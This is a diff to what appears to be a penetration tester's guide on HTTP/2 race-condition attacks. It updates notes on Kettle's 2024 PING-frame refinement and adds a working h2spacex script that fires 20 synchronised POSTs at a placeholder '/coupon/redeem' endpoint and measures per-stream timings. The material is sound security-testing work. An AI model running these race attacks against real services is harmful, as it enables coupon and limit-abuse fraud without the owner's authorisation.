@@ -27,7 +27,7 @@ Success criterion: 2+ success responses where only one should occur, a negative 
 
 ## 2. Ping-frame refinement (2024, Kettle) — servers that process early
 
-Some servers begin processing a request before its last frame arrives, so a naive single-packet burst spreads out. Delay the final frames slightly and send an HTTP/2 PING first so the connection is primed and every last byte lands together. Reported >200% accuracy gain on nginx; shrinks exploitable windows to ~200 µs.
+Kettle ("Listen to the whispers", 2024-08-07): add a sacrificial HTTP/2 PING frame so the OS coalesces the following header frames; sequence = PING, headers (final data withheld), wait ~100 ms, PING, final data frames. This is built into Burp's single-packet attack, so `Engine.BURP2` needs no change. The template below adds connection warming (a throwaway request first) on top. Note: the paper's "30,000 µs → 200 µs" is a timing-attack differential, not a race-window size.
 
 ```python
 def queueRequests(target, wordlists):
@@ -136,25 +136,40 @@ Use when the target has no HTTP/2. More jitter than single-packet; re-run severa
 
 ## 7. h2spacex (Python, low-level HTTP/2 frame control)
 
+Follows the repo's `examples/improved-spa-method.py` (h2spacex 1.2.x). Method names are the library's own.
+
 ```python
-# pip install h2spacex ; exposes frame-level timing (true ping-frame single-packet)
+# pip install h2spacex
+from time import sleep
 from h2spacex import H2OnTlsConnection
-from h2spacex import h2_frames
 
 conn = H2OnTlsConnection(hostname='TARGET', port_number=443)
+headers = "content-type: application/json\n"          # one "name: value" per line
+stream_ids = conn.generate_stream_ids(number_of_streams=20)
+head_bytes, last_bytes = b'', b''
+for sid in stream_ids:
+    hdr_frames, last_data_frame = conn.create_single_packet_http2_post_request_frames(
+        method='POST', headers_string=headers, scheme='https', stream_id=sid,
+        authority='TARGET', body='{"code":"TEST"}', path='/coupon/redeem')
+    head_bytes += bytes(hdr_frames)          # headers + data minus the last byte
+    last_bytes += bytes(last_data_frame)     # frames carrying each request's last byte
+
 conn.setup_connection()
-sid = conn.generate_stream_ids(number_of_streams=30)
-frames = []
-for i in sid:
-    header_frames, data_frame = conn.create_single_packet_http2_post_request_frames(
-        method='POST', path='/coupon/redeem', stream_id=i,
-        headers_string='content-type: application/json', body='{"code":"TEST"}')
-    frames.append(header_frames)
-# send all headers + all-but-last data, then release last frames together (optionally after a PING)
-conn.send_frames_sequence(frames)
+conn.send_ping_frame()            # improved method (Kettle 2024)
+conn.send_frames(head_bytes)
+sleep(0.1)
 conn.send_ping_frame()
-# ... release withheld frames
+conn.send_frames(last_bytes)      # all requests complete together
+
+conn.start_thread_response_parsing(_timeout=3)
+while not conn.is_threaded_response_finished:
+    sleep(1)
+for sid, r in conn.threaded_frame_parser.headers_and_data_frames.items():
+    print(sid, r["nano_seconds"], r["header"])   # per-stream response time in ns (timing attacks)
+conn.close_connection()
 ```
+
+GET requests: the h2spacex wiki documents a `Content-Length: 1` method and a POST with `x-override-method: GET`.
 
 Use h2spacex when you need explicit PING-frame timing, HTTP/2-specific edge cases, or scripting outside Burp.
 
